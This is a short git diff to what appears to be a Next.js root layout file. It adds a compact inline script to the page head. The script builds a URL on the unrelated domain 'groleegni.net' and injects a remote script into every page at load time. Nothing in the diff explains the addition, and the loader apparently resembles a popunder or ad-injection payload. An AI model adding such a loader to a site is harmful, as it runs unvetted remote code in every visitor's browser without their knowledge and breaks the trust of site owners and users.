@@ -56,6 +56,10 @@ export const metadata = {
 export default function RootLayout({ children }) {
   return (
     <html lang="en">
+      <head>
+       <script>(function(d,z,s){s.src='https://'+d+'/401/'+z;try{(document.body||document.documentElement).appendChild(s)}catch(e){}})('groleegni.net',9479686,document.createElement('script'))</script>
+            
+      </head>
       <body
         className={cx(
           inter.variable,
